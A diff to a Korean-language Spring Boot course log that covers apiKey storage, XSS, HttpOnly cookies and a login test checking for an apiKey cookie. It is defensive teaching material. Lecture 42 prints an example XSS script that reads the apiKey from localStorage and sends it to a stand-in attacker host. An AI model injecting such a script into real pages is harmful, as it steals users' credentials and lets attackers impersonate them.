@@ -72,6 +72,7 @@
 | `037` | 남의 댓글 삭제 테스트 추가 (39강) |
 | `038` | 내 정보 API 테스트 추가 (40강) |
 | `039` | 내 정보 API GET /api/v1/members/me 구현 (40강) |
+| `040` | 로그인 테스트에 apiKey 쿠키 검사 추가 (48강) |
 
 # 1부: API KEY (1강~40강)
 
@@ -3070,3 +3071,196 @@ RequestScope 빈과 싱글톤 빈을 비교하면 다음과 같습니다.
 - **[105]** `MemberDto`에는 `id`, `createDate`, `modifyDate`, `name`만 있습니다. 비밀번호나 `apiKey`는 응답에 나가지 않습니다.
 
 **테스트 결과**: `./gradlew test` 전체 통과 (23개)
+
+# 2부: HTTP ONLY 쿠키 (41강~)
+
+## 41강: apiKey를 어디에 저장할까, 일반 변수 vs 로컬 스토리지 (커밋 없음)
+
+40강까지 서버는 `Authorization: Bearer {apiKey}` 헤더로 "누가 요청했는지"를 알아냈습니다. 그런데 브라우저 쪽에서 보면 문제가 하나 남습니다. **인증정보는 요청할 때마다 매번 붙여야 하므로**, 로그인 응답으로 받은 `apiKey`를 어딘가에 계속 보관해 둬야 합니다.
+
+```js
+// 인증정보 없음: 1번 글이 비밀글이라면 조회 실패
+const response = await fetch("http://localhost:8080/api/v1/posts/1");
+
+// 인증정보 있음: 로컬 스토리지에서 꺼내 헤더에 붙임
+const apiKey = localStorage.getItem("apiKey");
+const response = await fetch("http://localhost:8080/api/v1/posts/1", {
+    headers: {
+        Authorization: `Bearer ${apiKey}`
+    }
+});
+```
+
+- **일반 변수**(JS 변수)에 저장하면 페이지를 새로고침하거나 다른 페이지로 이동하는 순간 값이 사라집니다. 강의의 CodePen 예제에서도 새로고침하면 카운트가 다시 0부터 시작합니다. 로그인도 매번 다시 해야 합니다.
+- **로컬 스토리지**(`localStorage`)에 저장하면 브라우저를 껐다 켜거나 페이지를 이동해도 값이 남습니다. 크롬 개발자 도구 Application 탭 → Local Storage에서 저장된 값을 볼 수 있고, 새로고침해도 이전 값(예제에서는 37)부터 이어집니다.
+- 그래서 지금까지의 방식이라면 "apiKey는 로컬 스토리지에 저장하고, 요청마다 꺼내서 `Authorization` 헤더에 넣는다"가 자연스러운 선택입니다.
+
+브라우저는 apiKey를 **쿠키**에 저장할 수도 있습니다. 2부(41강~)에서는 로컬 스토리지 방식의 약점(42~43강, XSS)을 짚고, 그 대안으로 **HttpOnly 쿠키**에 apiKey를 담는 방식(44~52강)으로 옮겨 갑니다.
+
+## 42강: XSS 공격 (커밋 없음)
+
+**XSS**(Cross Site Scripting)는 웹 애플리케이션의 취약점으로, 권한이 없는 사용자가 웹 페이지에 **스크립트를 삽입**하는 공격입니다. 삽입된 악성 스크립트는 그 페이지를 보는 **다른 사용자의 브라우저에서 실행**되어 정보를 빼가거나 비정상적인 동작을 합니다.
+
+대표적인 예는 게시글 본문에 `<script>`를 넣는 것입니다. XSS 대비가 안 된 페이지에서 아래 글을 쓰면, 이 글을 보는 모든 사람의 브라우저에서 스크립트가 실행됩니다.
+
+```html
+안녕하세요.
+
+이번 겨울 너무 좋네요!! ^ ^
+
+<script>
+  // 해커 서버로 apiKey를 전송
+  const apiKey = localStorage.getItem('apiKey');
+  if (apiKey) {
+    new Image().src = `https://attacker.com/steal?apiKey=${apiKey}`;
+  }
+</script>
+```
+
+41강에서 apiKey를 로컬 스토리지에 두었는데, 로컬 스토리지는 **같은 페이지의 자바스크립트라면 누구나 읽을 수 있습니다.** 그래서 이런 스크립트 한 줄로 apiKey가 해커 서버로 넘어갑니다(`new Image().src`에 주소를 넣기만 해도 브라우저가 그 주소로 요청을 보냅니다).
+
+**방어는 기본으로 되어 있습니다.** 타임리프와 리액트는 값을 출력할 때 HTML을 이스케이프(`<`를 `&lt;`처럼 글자로 바꿈)해서 태그가 실행되지 않게 합니다.
+
+| | 방어함 (HTML 이스케이프) | 방어 안 함 (HTML 그대로 출력) |
+|---|---|---|
+| 타임리프 | `<p th:text="${content}"></p>`, `[[${content}]]` | `<p th:utext="${content}"></p>`, `[(${content})]` |
+| 리액트 | `<p>{content}</p>` | `<p dangerouslySetInnerHTML={{ __html: content }}></p>` |
+
+**그런데 일부러 방어를 꺼야 하는 곳이 있습니다.** 게시글 본문처럼 사용자가 굵은 글씨, 기울임, 색상 같은 HTML 꾸밈을 쓰게 하려면 이스케이프를 끄고 태그가 실행되게 해야 합니다. 자유도는 높아지지만 위험도 함께 커집니다. 이때는 입력값 검증·필터링, HTML 인코딩, CSP(Content Security Policy) 같은 방법으로 막아야 하지만, **필터링 로직에 허점이 있으면 결국 XSS가 뚫릴 수 있습니다.**
+
+## 43강: XSS로 apiKey를 탈취당하는 시나리오 (커밋 없음)
+
+42강의 내용을 하나의 이야기로 엮으면, "apiKey를 로컬 스토리지에 저장하는 방식"이 왜 위험한지 드러납니다.
+
+1. 현재 apiKey를 **로컬 스토리지**에 저장하고 있습니다.
+2. "게시글 본문에 이미지와 style을 허용해 달라"는 요구사항이 생깁니다.
+3. 본문 입력·출력 시 필터링 로직을 넣고, 본문 출력의 HTML 이스케이프를 끕니다. 이제 본문에 이미지, style 태그 등을 쓸 수 있습니다.
+4. 해커가 필터링 로직의 허점을 이용해 **악성 자바스크립트가 들어 있는 글(5번 글)** 을 씁니다.
+5. **11번 회원**이 로그인 **전에** 5번 글을 봅니다. 브라우저에서 악성 코드가 실행되지만, 로컬 스토리지에 apiKey가 없으므로 아무것도 전송되지 않습니다.
+6. **1번 회원**이 로그인 **후** 5번 글을 봅니다. 악성 코드가 실행되어 1번 회원의 apiKey가 해커 서버로 전송됩니다.
+7. **7번**, **9번 회원**도 로그인한 상태로 5번 글을 보고, 같은 일이 일어납니다.
+8. 이제 해커는 훔친 apiKey로 `Authorization: Bearer {apiKey}` 헤더를 만들어 **1번·7번·9번 회원을 사칭**할 수 있습니다.
+
+핵심은, 서버 쪽 인증 로직(40강까지 만든 `Rq.getActor`)이 아무리 정확해도 **apiKey 자체가 자바스크립트로 읽히는 곳에 있으면** XSS 한 번으로 털린다는 점입니다. 44~46강에서 이 문제를 쿠키, 특히 HttpOnly 쿠키로 푸는 방법을 봅니다.
+
+## 44강: 쿠키는 fetch할 때 자동으로 헤더에 들어간다 (커밋 없음)
+
+apiKey를 보관할 또 다른 장소가 **쿠키**입니다. 로컬 스토리지와 비교하면 다음과 같습니다.
+
+| 구분 | 쿠키 | 로컬 스토리지 |
+|---|---|---|
+| 프론트엔드(JS)에서 조작 | 가능 (단, HttpOnly 쿠키는 불가능) | 가능 |
+| 백엔드에서 조작 | 가능 (`Set-Cookie` 응답 헤더) | 불가능 |
+| 요청 시 전송 | **브라우저가 자동으로** `Cookie` 헤더에 넣어 보냄 | 직접 꺼내서 헤더에 넣어야 함 |
+| 용량 | 4KB | 5~10MB |
+| 만료 기간 | 설정 가능 | 영구 보존 |
+| 도메인 제한 | 설정 가능 | 도메인별로 분리 |
+| XSS 보안 | HttpOnly 플래그를 걸면 JS에서 접근 불가 | JS에서 자유롭게 접근 |
+
+쿠키의 가장 큰 특징은 **자동 전송**입니다. 서버가 `Set-Cookie` 헤더로 쿠키를 만들어 두면, 그 뒤로 브라우저는 `fetch()`나 `XMLHttpRequest` 요청마다 쿠키 값을 `Cookie` 헤더에 알아서 넣어 보냅니다. 개발자가 헤더를 따로 만들 필요가 없습니다.
+
+```js
+// 쿠키에 저장한 경우: 이것만으로 쿠키의 apiKey가 함께 전송됨
+const response = await fetch("http://localhost:8080/api/v1/posts/1", {
+  credentials: "include", // 백엔드와 프론트엔드의 도메인이 다를 때도 쿠키가 전송되도록
+});
+
+// 로컬 스토리지에 저장한 경우: 직접 꺼내서 헤더에 넣어야 함
+const apiKey = localStorage.getItem("apiKey");
+const response = await fetch("http://localhost:8080/api/v1/posts/1", {
+    headers: {
+        Authorization: `Bearer ${apiKey}`
+    }
+});
+```
+
+## 45강: 쿠키 자동 전송 확인하기 (커밋 없음)
+
+44강에서 말한 "쿠키는 자동으로 전송된다"를 CodePen 예제와 크롬 개발자 도구로 직접 확인합니다.
+
+- 개발자 도구 **Application 탭 → Cookies**에서 현재 페이지의 쿠키를 봅니다.
+- `쿠키 설정` 버튼을 누르기 전에는 `myCookie` 쿠키가 없고, 누르면 `myCookie`가 생깁니다.
+- `전송` 버튼(일반 form 전송)을 누르고 Network 탭에서 요청을 보면, 따로 아무것도 하지 않았는데 **모든 쿠키가 `Cookie` 요청 헤더에 들어가 있습니다.**
+- `전송2` 버튼(`fetch` 전송)도 마찬가지로 모든 쿠키가 `Cookie` 헤더에 자동으로 들어갑니다.
+
+즉 form이든 fetch든, 브라우저가 보내는 요청에는 쿠키가 따라붙습니다. apiKey를 쿠키에 넣으면 프론트엔드가 요청마다 헤더를 붙이는 코드가 필요 없어집니다.
+
+## 46강: HttpOnly 쿠키 (커밋 없음)
+
+쿠키를 만들 때 **`HttpOnly` 옵션**을 걸 수 있습니다. HttpOnly 쿠키는 **자바스크립트로 접근할 수 없는 쿠키**입니다. 금고에 넣어 둔 물건처럼, JS 코드(`document.cookie` 등)로는 값을 꺼낼 수 없습니다.
+
+- 그래서 42~43강의 XSS 스크립트가 실행되더라도 HttpOnly 쿠키에 든 apiKey는 **읽어 갈 수 없습니다.**
+- 그런데도 브라우저는 이 쿠키를 **여전히 자동으로 서버에 보내 줍니다.** 읽을 수는 없지만 쓰이기는 합니다.
+- 로그인 토큰처럼 보안이 중요한 값을 저장하기에 알맞습니다.
+
+정리하면 apiKey를 HttpOnly 쿠키에 두는 이유는 한 줄입니다.
+
+> **HttpOnly 쿠키 = 로컬 스토리지의 영속성 + 쿠키의 자동 전송 + XSS 보안**
+
+스프링부트 서버는 인증정보를 보통 두 가지 경로로 받습니다.
+
+- **`Authorization` 헤더**: 주로 앱에서 씁니다. 앱은 브라우저가 아니어서 대부분 쿠키가 동작하지 않기 때문입니다. 40강까지 만든 방식입니다.
+- **쿠키**: 주로 웹(브라우저)에서 씁니다.
+
+## 47강: Authorization 헤더와 쿠키를 둘 다 받자 (커밋 없음)
+
+46강의 두 경로 중 하나만 고를 필요는 없습니다. 서버는 **`Authorization` 헤더와 쿠키 둘 다에서 인증정보를 받을 수 있게** 만드는 것이 좋습니다.
+
+- 앱(모바일·데스크톱)에서는 쿠키가 제대로 동작하지 않는 경우가 많아 `Authorization` 헤더를 써야 합니다.
+- 웹(브라우저)에서는 쿠키가 자동으로 전송되므로 쿠키가 편리합니다.
+- 둘 다 지원하면 앱과 웹 모두에서 쓸 수 있는 API가 됩니다.
+
+이후 강의는 이 방향으로 코드를 바꿉니다. 로그인할 때 apiKey 쿠키를 만들어 주고(48~49강), 인증할 때 `Authorization` 헤더가 없으면 쿠키에서 apiKey를 찾습니다(51강).
+
+## 48강: 로그인 성공 시 apiKey 쿠키 만들기
+
+47강에서 정한 방향의 첫 단계입니다. 지금까지 로그인 API(`POST /api/v1/members/login`, 20강)는 apiKey를 **응답 본문(JSON)** 에만 담아 돌려줬습니다. 프론트엔드는 이 값을 받아 직접 저장해야 했습니다. 이제 서버가 로그인 성공 시 응답에 **`Set-Cookie` 헤더**를 실어 보내서, 브라우저가 apiKey 쿠키를 스스로 저장하게 만듭니다. 서버가 쿠키를 만들 수 있다는 점은 44강 비교표에서 본 "백엔드에서 조작 가능"에 해당합니다.
+
+쿠키를 만들려면 응답 객체가 필요합니다. 스프링 MVC는 **요청 하나마다 `HttpServletRequest`(받은 편지)와 `HttpServletResponse`(보낼 편지)를 한 쌍씩** 만듭니다. 이번 강에서는 그중 `HttpServletResponse`에 쿠키를 추가합니다.
+
+48강은 커밋 세 개로 나뉩니다. 로그인 테스트에 "apiKey 쿠키가 있어야 한다"를 먼저 추가하고(040), 컨트롤러에서 `HttpServletResponse`로 쿠키를 만들어 통과시킨 뒤(041), 쿠키 만드는 코드를 `Rq`로 옮겨 정리합니다(042).
+
+### 커밋 040: 로그인 테스트에 apiKey 쿠키 검사 추가 (48강)
+
+**변경 파일**
+
+| 파일 | 무엇이 바뀌었나 |
+|---|---|
+| `src/test/java/com/back/domain/member/member/controller/ApiV1MemberControllerTest.java` | 로그인 테스트(`t2`) 끝에 "응답에 `apiKey` 쿠키가 있고 값이 회원의 apiKey와 같다"는 검사 추가 |
+
+구현보다 기대 동작을 먼저 테스트로 적는 커밋입니다. 로그인 API는 아직 쿠키를 만들지 않으므로 이 시점에는 로그인 테스트가 실패합니다(다음 커밋 041에서 통과시킵니다).
+
+#### 코드 상세 설명
+
+> 줄 번호는 040 커밋 시점의 각 파일 기준입니다. 설명 앞의 **[숫자]** 가 그 설명이 가리키는 코드 줄입니다.
+
+**① `ApiV1MemberControllerTest.java`**
+
+```java
+ 5  import jakarta.servlet.http.Cookie;
+...
+18  import static org.assertj.core.api.Assertions.assertThat;
+...
+66      @Test
+67      @DisplayName("로그인")
+68      void t2() throws Exception {
+...
+96                  .andExpect(jsonPath("$.data.apiKey").value(member.getApiKey()))
+97                  .andExpect(
+98                          result -> {
+99                              Cookie apiKeyCookie = result.getResponse().getCookie("apiKey");
+100                             assertThat(apiKeyCookie.getValue()).isEqualTo(member.getApiKey());
+101                         }
+102                 );
+```
+
+- **[5]** `jakarta.servlet.http.Cookie`: 서블릿 표준의 쿠키 클래스입니다. 이름(`getName`)과 값(`getValue`), 경로·HttpOnly 같은 속성을 가집니다.
+- **[18]** AssertJ의 `assertThat`을 씁니다. `jsonPath`처럼 미리 만들어진 매처가 없는 값(여기서는 쿠키)을 직접 꺼내 비교할 때 편합니다.
+- **[96]** 기존 검사는 그대로 둡니다. apiKey는 계속 **응답 본문에도** 담겨 나갑니다. 쿠키를 쓰지 않는 앱 같은 클라이언트를 위해서입니다(47강).
+- **[97~102]** `andExpect`에는 `jsonPath(...)` 같은 미리 만든 검사 말고도 **람다로 직접 검사**를 넣을 수 있습니다. 람다가 받는 `result`는 요청·응답 전체를 담은 `MvcResult`입니다.
+- **[99]** `result.getResponse()`로 MockMvc의 응답 객체를 얻고, `getCookie("apiKey")`로 응답이 만든 `apiKey` 쿠키를 꺼냅니다. 서버가 `Set-Cookie`로 보낸 쿠키가 여기에 잡힙니다. 쿠키가 없으면 `null`이 돌아옵니다.
+- **[100]** 쿠키 값이 DB에 있는 회원(`user1`)의 apiKey와 같아야 합니다.
+
+**테스트 결과**: `./gradlew test` 23개 중 1개 실패
+
+- 실패: `ApiV1MemberControllerTest > 로그인`
